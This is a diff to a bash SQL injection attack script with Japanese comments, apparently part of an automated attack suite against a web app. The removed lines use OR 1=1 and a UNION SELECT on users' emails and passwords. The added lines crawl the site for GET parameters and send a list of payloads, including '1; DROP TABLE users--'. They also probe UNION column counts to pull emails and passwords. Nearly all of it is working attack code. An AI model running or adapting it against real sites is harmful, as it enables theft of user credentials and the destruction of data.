@@ -1,6 +1,6 @@
 #!/bin/bash
 # SQLインジェクション
-# 検索機能の生SQL直結を悪用してデータを窃取
+# クロールで発見したGETパラメータ付きエンドポイントに対して試行
 
 source "$(dirname "$0")/common.sh"
 
@@ -13,47 +13,105 @@ log "ログイン: $EMAIL"
 login "$EMAIL" "$PASS" > /dev/null
 sleep_delay
 
-# Step1: 通常検索でレスポンスを観察
-log "通常検索で動作確認..."
-NORMAL=$(get "/search/results?q=test")
-COUNT=$(echo "$NORMAL" | grep -oP '\d+ 件' | head -1)
-ok "通常検索結果: $COUNT"
-sleep_delay
-
-# Step2: シングルクォートでエラーを誘発（SQLi の有無を確認）
-log "SQLi 確認: シングルクォートを挿入..."
-RESP=$(get "/search/results?q=%27")
-if echo "$RESP" | grep -qi "error\|exception\|syntax\|sqlstate"; then
-    ok "SQLエラーが返ってきた → SQLi 確認"
-elif echo "$RESP" | grep -q "件"; then
-    warn "エラーなし。ブラインドSQLi の可能性"
+# Step1: クロールでGETパラメータを持つエンドポイントを発見
+log "Step1: サイトをクロールしてGETパラメータ付きエンドポイントを発見..."
+if [ ! -f "$DISCOVERED_URLS" ]; then
+    crawl_site
 fi
+
+# クロール済みURLからクエリパラメータを持つものと、フォームのactionを収集
+PARAM_ENDPOINTS=()
+
+# HTMLページ内の <form> の action と method=GET のものを探す
+log "Step2: GETパラメータを持つページを探索..."
+while IFS= read -r path; do
+    BODY=$(get "$path")
+    # GET フォームのaction
+    GET_FORMS=$(echo "$BODY" | grep -oP '<form[^>]+method=["\']?get["\']?[^>]*>' | grep -oP 'action="\K/[^"]+' )
+    for form_action in $GET_FORMS; do
+        ok "GETフォーム発見: $form_action (from $path)"
+        PARAM_ENDPOINTS+=("$form_action")
+    done
+    # href に ? を含むリンク
+    QUERY_LINKS=$(echo "$BODY" | grep -oP 'href="\K/[^"]+\?[^"]+' | grep -v "page=")
+    for link in $QUERY_LINKS; do
+        ok "クエリパラメータ付きURL発見: $link"
+        PARAM_ENDPOINTS+=("$(echo "$link" | cut -d? -f1)")
+    done
+    sleep 0.1
+done < <(head -30 "$DISCOVERED_URLS" 2>/dev/null)
 sleep_delay
 
-# Step3: OR 1=1 で全件取得
-log "OR 1=1 で全件取得..."
-ALL=$(get "/search/results?q=%27+OR+%271%27%3D%271")
-ALL_COUNT=$(echo "$ALL" | grep -oP '\d+ 件' | head -1)
-ok "OR 1=1 結果: $ALL_COUNT"
-sleep_delay
-
-# Step4: UNION SELECT でユーザー情報を窃取
-log "UNION SELECT でユーザー情報を取得..."
-UNION=$(get "/search/results?q=%27+UNION+SELECT+id%2Cemail%2Cpassword%2C4+FROM+users--+-")
-if echo "$UNION" | grep -qi "@example.com"; then
-    ok "UNION SELECT 成功 → ユーザー情報を取得:"
-    echo "$UNION" | grep -oP '[a-zA-Z0-9._%+-]+@example\.com' | sort -u
-else
-    # カラム数が合わない場合は別パターンを試す
-    log "カラム数調整中..."
-    for cols in "1,2,3" "1,2,3,4,5" "id,title,body" "id,title,body,4,5"; do
-        RESP=$(get "/search/results?q=%27+UNION+SELECT+${cols}+FROM+users--+-")
-        if echo "$RESP" | grep -qi "@"; then
-            ok "カラム数 $cols で成功"
-            break
+# 発見したエンドポイントがなければよくあるパターンをフォールバックで試す
+if [ ${#PARAM_ENDPOINTS[@]} -eq 0 ]; then
+    log "クロールで未発見。よくあるパターンを直接試行..."
+    FALLBACK_PATHS=("/search/results" "/search" "/api/search" "/users" "/products")
+    for path in "${FALLBACK_PATHS[@]}"; do
+        CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+            -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL${path}?q=test")
+        if [ "$CODE" = "200" ]; then
+            ok "検索エンドポイント発見: $path"
+            PARAM_ENDPOINTS+=("$path")
         fi
-        sleep 0.3
+        sleep 0.2
     done
 fi
+
+# Step3: 発見したエンドポイントにSQLiを試行
+log "Step3: 発見したエンドポイントにSQLiペイロードを送信..."
+SQLI_PAYLOADS=(
+    "'"
+    "'--"
+    "' OR '1'='1"
+    "' OR 1=1--"
+    "' UNION SELECT 1--"
+    "1; DROP TABLE users--"
+)
+
+# パラメータ名の候補
+PARAM_NAMES=("q" "search" "query" "id" "keyword" "term" "s" "name")
+
+for endpoint in $(printf '%s\n' "${PARAM_ENDPOINTS[@]}" | sort -u | head -5); do
+    log "対象: $endpoint"
+    for param in "${PARAM_NAMES[@]}"; do
+        # まず正常なリクエストでパラメータが有効か確認
+        NORMAL_CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+            -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+            "$BASE_URL${endpoint}?${param}=test")
+        [ "$NORMAL_CODE" != "200" ] && continue
+
+        NORMAL_BODY=$(get "${endpoint}?${param}=test")
+        ok "有効なパラメータ発見: ${endpoint}?${param}= (HTTP $NORMAL_CODE)"
+
+        for payload in "${SQLI_PAYLOADS[@]}"; do
+            ENC=$(python3 -c "import urllib.parse; print(urllib.parse.quote('$payload'))" 2>/dev/null || echo "$payload")
+            RESP=$(get "${endpoint}?${param}=${ENC}")
+            CODE=$(curl -s -o /dev/null -w "%{http_code}" \
+                -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+                "$BASE_URL${endpoint}?${param}=${ENC}")
+
+            if echo "$RESP" | grep -qiE "error|exception|syntax error|sqlstate|mysql|ora-[0-9]"; then
+                ok "SQLエラー検出: param=$param payload='$payload' → HTTP $CODE"
+                echo "$RESP" | grep -iE "error|exception|syntax" | head -3
+            elif echo "$RESP" | grep -q "@" && ! echo "$NORMAL_BODY" | grep -q "@"; then
+                ok "SQLiで追加データ取得: param=$param payload='$payload'"
+            fi
+            sleep 0.3
+        done
+
+        # UNION SELECT でカラム数を探る
+        log "UNION SELECT カラム数探索: ${endpoint}?${param}=..."
+        for n in 1 2 3 4 5 6; do
+            COLS=$(seq 1 $n | tr '\n' ',' | sed 's/,$//')
+            ENC=$(python3 -c "import urllib.parse; print(urllib.parse.quote(\"' UNION SELECT $COLS-- \"))" 2>/dev/null)
+            RESP=$(get "${endpoint}?${param}=${ENC}")
+            if echo "$RESP" | grep -qiE "@|email|password" && ! echo "$NORMAL_BODY" | grep -qiE "@|password"; then
+                ok "UNION SELECT $n カラムで追加データ取得成功"
+            fi
+            sleep 0.2
+        done
+        break  # 有効なパラメータが見つかったら次のエンドポイントへ
+    done
+done
 
 log "SQLi 攻撃完了"
